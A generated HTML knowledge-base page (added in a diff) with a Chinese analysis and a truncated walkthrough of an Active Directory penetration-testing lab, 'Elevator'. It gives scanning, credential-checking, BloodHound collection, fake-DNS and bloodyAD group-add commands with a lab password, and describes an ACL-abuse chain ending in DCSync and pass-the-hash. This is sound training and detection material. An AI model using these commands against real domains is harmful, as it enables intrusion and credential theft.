@@ -1,0 +1,266 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>The Hackers Labs 靶场-Elevator 通关实录（AD 域 ACL 滥用提权） - 安全知识库</title>
+    <style>
+        :root {
+            --primary: #2196f3;
+            --primary-dark: #1976d2;
+            --accent: #00bcd4;
+            --bg: #f5f7fa;
+            --card-bg: #ffffff;
+            --text: #333;
+            --text-light: #666;
+            --border: #e0e0e0;
+            --tag-bg: #e3f2fd;
+            --tag-text: #1565c0;
+            --danger: #f44336;
+        }
+        * { margin: 0; padding: 0; box-sizing: border-box; }
+        body {
+            font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, "Helvetica Neue", Arial, "PingFang SC", "Microsoft YaHei", sans-serif;
+            background: var(--bg);
+            color: var(--text);
+            line-height: 1.6;
+        }
+        /* 顶部横幅 */
+        .hero {
+            background: linear-gradient(135deg, var(--primary), var(--accent));
+            color: #fff;
+            padding: 60px 20px 40px;
+            text-align: center;
+            box-shadow: 0 4px 20px rgba(0,0,0,.15);
+        }
+        .hero h1 { font-size: 2.4em; margin-bottom: 10px; }
+        .hero p { font-size: 1.1em; opacity: .9; }
+        .hero .stats { margin-top: 20px; display: flex; justify-content: center; gap: 30px; flex-wrap: wrap; }
+        .hero .stat { text-align: center; }
+        .hero .stat .num { font-size: 2em; font-weight: 700; }
+        .hero .stat .label { font-size: .85em; opacity: .85; }
+        /* 导航/筛选 */
+        .toolbar {
+            background: var(--card-bg);
+            padding: 15px 20px;
+            border-bottom: 1px solid var(--border);
+            position: sticky; top: 0; z-index: 100;
+            box-shadow: 0 2px 8px rgba(0,0,0,.06);
+        }
+        .toolbar-inner {
+            max-width: 1200px; margin: 0 auto;
+            display: flex; gap: 12px; align-items: center; flex-wrap: wrap;
+        }
+        .toolbar input[type="text"] {
+            flex: 1; min-width: 200px;
+            padding: 8px 14px; border: 1px solid var(--border);
+            border-radius: 20px; font-size: .95em; outline: none;
+        }
+        .toolbar input[type="text"]:focus { border-color: var(--primary); }
+        .toolbar select {
+            padding: 8px 12px; border: 1px solid var(--border);
+            border-radius: 20px; background: #fff; cursor: pointer; font-size: .9em;
+        }
+        /* 标签云 */
+        .tag-cloud {
+            max-width: 1200px; margin: 20px auto; padding: 0 20px;
+            display: flex; gap: 10px; flex-wrap: wrap; justify-content: center;
+        }
+        .tag-cloud a {
+            padding: 5px 14px; background: var(--tag-bg); color: var(--tag-text);
+            border-radius: 15px; text-decoration: none; font-size: .85em;
+            transition: .2s;
+        }
+        .tag-cloud a:hover { background: var(--primary); color: #fff; }
+        .tag-cloud a .count { opacity: .6; font-size: .85em; }
+        /* 文章列表 */
+        .container { max-width: 1200px; margin: 0 auto; padding: 20px; }
+        .article-grid {
+            display: grid; grid-template-columns: repeat(auto-fill, minmax(340px, 1fr));
+            gap: 20px;
+        }
+        .card {
+            background: var(--card-bg); border-radius: 12px; overflow: hidden;
+            box-shadow: 0 2px 12px rgba(0,0,0,.08); transition: .25s;
+            display: flex; flex-direction: column;
+        }
+        .card:hover { transform: translateY(-4px); box-shadow: 0 8px 24px rgba(0,0,0,.12); }
+        .card-banner { width: 100%; height: 170px; object-fit: cover; background: linear-gradient(135deg,#eceff1,#cfd8dc); }
+        .card-body { padding: 16px 18px; flex: 1; display: flex; flex-direction: column; }
+        .card-meta { font-size: .8em; color: var(--text-light); margin-bottom: 8px; }
+        .card-meta .site-badge {
+            display: inline-block; padding: 2px 8px; border-radius: 10px;
+            background: var(--tag-bg); color: var(--tag-text); margin-right: 8px; font-weight: 600;
+        }
+        .card-title { font-size: 1.05em; font-weight: 600; margin-bottom: 8px; line-height: 1.4; }
+        .card-title a { color: var(--text); text-decoration: none; }
+        .card-title a:hover { color: var(--primary); }
+        .card-summary { font-size: .88em; color: var(--text-light); flex: 1; }
+        .card-tags { margin-top: 10px; display: flex; gap: 6px; flex-wrap: wrap; }
+        .card-tag {
+            padding: 2px 10px; border-radius: 12px; font-size: .75em;
+            background: var(--tag-bg); color: var(--tag-text);
+        }
+        .card-tag.unmatched { background: #fff3e0; color: #e65100; }
+        .card-footer { margin-top: 12px; display: flex; justify-content: space-between; align-items: center; }
+        .card-footer a.read { color: var(--primary); text-decoration: none; font-size: .85em; font-weight: 600; }
+        .card-footer a.read:hover { text-decoration: underline; }
+        /* 单文章详情 */
+        .detail { max-width: 860px; margin: 0 auto; padding: 30px 20px 60px; }
+        .detail h1 { margin-bottom: 12px; line-height: 1.3; }
+        .detail .meta { color: var(--text-light); margin-bottom: 24px; font-size: .9em; }
+        .detail .analysis {
+            background: var(--card-bg); border-radius: 12px; padding: 24px 28px;
+            box-shadow: 0 2px 12px rgba(0,0,0,.06); white-space: pre-wrap;
+            line-height: 1.8; font-size: .95em;
+        }
+        .detail .section-title { margin: 20px 0 10px; font-size: 1.1em; color: var(--primary-dark); }
+        .back-link { color: var(--primary); text-decoration: none; margin-bottom: 20px; display: inline-block; }
+        .back-link:hover { text-decoration: underline; }
+        .empty { text-align: center; padding: 60px 20px; color: var(--text-light); }
+        footer { text-align: center; padding: 30px; color: var(--text-light); font-size: .85em; }
+        @media (max-width: 600px) {
+            .hero h1 { font-size: 1.6em; }
+            .article-grid { grid-template-columns: 1fr; }
+        }
+    </style>
+</head>
+<body>
+    <div class="hero">
+        <h1>📡 安全知识库</h1>
+        <p>技术博客文章 AI 分析与可视化收集</p>
+    </div>
+<div class="detail">
+    <a class="back-link" href="../index.html">← 返回列表</a>
+    <h1>The Hackers Labs 靶场-Elevator 通关实录（AD 域 ACL 滥用提权）</h1>
+    <p style="color:#999;font-size:.9em;font-style:italic;margin-bottom:16px;">原标题：The Hackers Labs-Elevator</p>
+    <div class="meta">
+        <span class="site-badge" style="display:inline-block;padding:2px 8px;border-radius:10px;background:#e3f2fd;color:#1565c0;font-weight:600;">xz</span>
+        发布日期：2026-01-12
+ · 作者：Wh1teSu · <a href="https://xz.aliyun.com/news/91139" target="_blank" rel="noopener" style="color:#2196f3;">查看原文 ↗</a>    </div>
+
+    <div style="margin-bottom:16px;">
+        <strong>原始标签：</strong>
+        <span style="padding:2px 8px;background:#f5f5f5;border-radius:8px;font-size:.8em;margin:2px;">渗透测试</span>
+    </div>
+
+    <div style="margin-bottom:20px;">
+        <strong>AI 匹配标签：</strong>
+        <div class="tag-group" style="margin-top:8px;">
+            <span class="card-tag" style="display:inline-block;padding:4px 12px;border-radius:12px;font-size:.9em;background:#e3f2fd;color:#1565c0;">主机安全</span>：横向移动、权限提升        </div>
+    </div>
+
+    <h2 class="section-title">📋 AI 分析报告</h2>
+    <div class="analysis">攻击事件背景：
+本文是 The Hackers Labs 渗透测试平台 Elevator 靶场的通关记录，属于授权渗透测试演练而非真实攻击事件。目标环境为 Windows Server 2022（Build 20348）域控制器（主机名 ELEVATOR，域名 bloodhound.thl）。靶场核心考察 Active Directory 访问控制列表（ACL）滥用能力：初始仅提供一个普通域用户凭据（john.smith），需通过链式 ACL 滥用构建从普通域用户到域管理员的完整提权路径。
+
+时间线：
+1. 信息收集：fscanPlus 扫描 192.168.69.2，发现 139/80/135/445/88 端口开放，NetBios 确认目标为域控制器（DC:BLOODHOUND\ELEVATOR）；
+2. 凭据验证：netexec 验证 john.smith 域凭据有效，确认域名 bloodhound.thl；
+3. AD 枚举：bloodhound-python 采集域数据（1 域、9 用户、57 组、4 OU），遇 DNS 超时用 dnschef 伪造解析；
+4. ACL 滥用链（六步）：AddSelf 加入 FINANZAS 组 → GenericAll 接管 MARY.JOHNSON → ForceChangePassword 接管 ROBERT.WILLIAMS → WriteDacl 接管 PATRICIA.BROWN → WriteOwner 夺取 OPERACIONES 组控制权并加入 → GenericAll 接管 MICHAEL.JONES；
+5. 主机接管：MICHAEL.JONES 对域控拥有 AdminTo 本地管理员权限，evil-winrm 获取远程 shell；
+6. 凭据转储：impacket-secretsdump 执行 DCSync（DRSUAPI 方法），导出全部域凭据（NTLM 哈希、Kerberos 密钥、krbtgt 哈希）；
+7. 最终控制：以 Administrador 的 NTLM 哈希执行 Pass-the-Hash 登录，获得域管理员权限。
+
+攻击原理：
+核心是 AD 中错误配置的 ACL 形成可串联的权限滥用路径：
+- AddSelf：将自身添加为组成员，继承组全部权限；
+- GenericAll：完全控制权，可重置密码/修改属性/添加 SPN/执行 DCSync；
+- ForceChangePassword：无需原密码强制重置目标密码；
+- WriteDacl：修改目标 DACL，给自己授予任意权限；
+- WriteOwner：修改对象所有者，成为所有者后天然可控制 DACL 实现完全接管；
+- AdminTo：对目标计算机的本地管理员权限。
+DCSync 滥用目录复制远程协议（DRSUAPI）模拟域控间复制行为，从 NTDS.dit 导出全部域凭据；Pass-the-Hash 利用 NTLM 认证协议特性直接以窃取的哈希完成认证，无需还原明文密码。
+
+攻击详情：
+完整攻击路径：john.smith →(AddSelf)→ FINANZAS →(GenericAll)→ MARY.JOHNSON →(ForceChangePassword)→ ROBERT.WILLIAMS →(WriteDacl)→ PATRICIA.BROWN →(WriteOwner)→ OPERACIONES →(GenericAll)→ MICHAEL.JONES →(AdminTo)→ ELEVATOR 域控 →(DCSync)→ Administrador。工具链包括 fscanPlus（扫描）、netexec（凭据验证）、bloodhound-python/BloodHound（AD 数据采集与攻击路径图分析）、bloodyAD（ACL 滥用与密码重置）、evil-winrm（WinRM 远程 shell）、impacket-secretsdump（DCSync 凭据转储）。攻击者通过 BloodHound 的 Outbound Object Control 与 Shortest Paths 功能逐节点追踪攻击链，体现了图数据库驱动的自动化攻击路径发现能力。
+
+攻击特征：
+1. 链式权限提升：单一弱权限不足以完成提权，但 AddSelf/GenericAll/ForceChangePassword/WriteDacl/WriteOwner/AdminTo 六种权限串联形成完整提权链，是典型的 AD 权限配置缺陷利用特征，对应 MITRE ATT&amp;CK 权限提升战术；
+2. 身份横向移动：攻击过程中连续接管 5 个用户账户（mary.johnson、robert.williams、patricia.brown、michael.jones、Administrador），以账户为跳板逐级扩散权限，最终 Pass-the-Hash 登录属于典型横向移动技术（ATT&amp;CK T1550.002）；
+3. 凭据导向攻击：全程围绕凭据展开（密码重置、哈希转储、哈希传递），符合现代内网攻击以凭据为核心的典型模式；
+4. 低噪声特征：全程仅使用合法管理协议（SMB/LDAP/WinRM/DRSUAPI）与开源渗透工具，未部署恶意文件或恶意进程，传统基于恶意进程/文件的检测手段难以发现；
+5. 靶场属性：所有重置密码统一为弱口令，环境为单域单主机实验环境，属于授权演练；但所演示的 ACL 滥用链、DCSync、PTH 技术与真实 APT 内网攻击手法高度一致，对主机威胁检测（AD 权限变更监控、DCSync 行为检测、异常密码重置检测）具有直接参考价值。</div>
+    <p style="margin-top:10px;color:#999;font-size:.8em;">分析时间：2026-12-20T00:48:41</p>
+
+    <h2 class="section-title">📄 文章正文</h2>
+    <p style="margin-bottom:10px;color:#666;font-size:.9em;"><strong>英文原标题：</strong>The Hackers Labs-Elevator</p>
+    <div class="analysis" style="white-space:pre-wrap;">The Hackers Labs-Elevator
+信息收集
+┌──(root㉿Penetration)-[/mnt/c/Users/Anonymous/Desktop/Tool/fscan/fscanplus]
+└─# ./fscanPlus_amd64 -h 192.168.69.2
+start infoscan
+192.168.69.2:139 open
+192.168.69.2:80 open
+192.168.69.2:135 open
+192.168.69.2:445 open
+192.168.69.2:88 open
+[*] alive ports len is: 5
+start vulscan
+[*] NetInfo
+[*]192.168.69.2
+   [-&gt;]elevator
+   [-&gt;]10.0.250.1
+   [-&gt;]192.168.69.2
+[*] WebTitle http://192.168.69.2       code:200 len:703    title:IIS Windows Server
+Read failed: EOF
+[*] NetBios  192.168.69.2    [+] DC:BLOODHOUND\ELEVATOR      Windows Version 10.0 Build 20348
+已完成 5/5
+[*] 扫描结束,耗时: 3.4486117s
+给了一个凭据
+User john.smith
+Password Rk436\#Z4&amp;
+查看完整域名
+┌──(root㉿Penetration)-[/mnt/c/Users/Anonymous/Desktop/Tool/fscan/fscanplus]
+└─# netexec smb 192.168.69.2
+SMB         192.168.69.2    445    ELEVATOR         [*] Windows Server 2022 Build 20348 x64 (name:ELEVATOR) (domain:bloodhound.thl) (signing:True) (SMBv1:False)
+添加bloodhound.thl到/etc/hosts
+echo &#34;192.168.69.2 bloodhound.thl&#34; &gt;&gt; /etc/hosts
+凭据验证
+┌──(root㉿Penetration)-[/mnt/c/Users/Anonymous/Desktop/Tool/fscan/fscanplus]
+└─# netexec smb 192.168.69.2 -d &#39;bloodhound.thl&#39; -u &#39;john.smith&#39; -p &#39;Rk436\#Z4&amp;&#39; --ignore-pw-decoding
+SMB         192.168.69.2    445    ELEVATOR         [*] Windows Server 2022 Build 20348 x64 (name:ELEVATOR) (domain:bloodhound.thl) (signing:True) (SMBv1:False)
+SMB         192.168.69.2    445    ELEVATOR         [+] bloodhound.thl\john.smith:Rk436\#Z4&amp;
+BloodHound 数据收集
+┌──(root㉿Penetration)-[/mnt/c/Users/Anonymous/Desktop]
+└─# bloodhound-python -c All -d &#39;bloodhound.thl&#39; -u &#39;john.smith&#39; -p &#39;Rk436\#Z4&amp;&#39; -ns 192.168.69.2 --zip
+INFO: BloodHound.py for BloodHound LEGACY (BloodHound 4.2 and 4.3)
+INFO: Found AD domain: bloodhound.thl
+INFO: Getting TGT for user
+WARNING: Failed to get Kerberos TGT. Falling back to NTLM authentication. Error: unpack requires a buffer of 4 bytes
+INFO: Connecting to LDAP server: elevator.bloodhound.thl
+INFO: Found 1 domains
+INFO: Found 1 domains in the forest
+INFO: Found 1 computers
+INFO: Connecting to LDAP server: elevator.bloodhound.thl
+INFO: Found 9 users
+INFO: Found 57 groups
+INFO: Found 2 gpos
+INFO: Found 4 ous
+INFO: Found 19 containers
+INFO: Found 0 trusts
+INFO: Starting computer enumeration with 10 workers
+INFO: Querying computer: elevator.bloodhound.thl
+INFO: Done in 00M 01S
+INFO: Compressing output into 20260112115612_bloodhound.zip
+如果报The DNS operation timed out错误，使用下面的命令伪造一下
+dnschef --fakeip 192.168.69.2
+导入
+ACL 滥用
+搜索JOHN.SMITH
+右键点击 john.smith 节点 → Mark User as Owned，然后：点击左侧菜单 Analysis
+选择 Shortest Paths to Domain Admins from Owned Principals
+报错NO DATA RETURNED FROM QUERY
+在右侧面板点击 Outbound Object Control，展开看他能控制什么对象
+从初始用户 JOHN.SMITH 开始，利用其对 FINANZAS 组的 AddSelf 权限（允许将自己添加为组成员）加入该组。成为 FINANZAS 组成员
+┌──(root㉿Penetration)-[/mnt/c/Users/Anonymous/Desktop]
+└─# bloodyAD --host 192.168.69.2 -d bloodhound.thl -u &#39;john.smith&#39; -p &#39;Rk436\#Z4&amp;&#39; add groupMember FINANZAS john.smith
+[+] john.smith added to FINANZAS
+现在继续追踪攻击链，右键点击 FINANZAS 节点，选择：Outbound Object Co
+...(正文已截断，完整内容请查看原文)</div>
+</div>
+    <footer>
+        由知识收集程序自动生成 · 数据来源：xz    </footer>
+</body>
+</html>
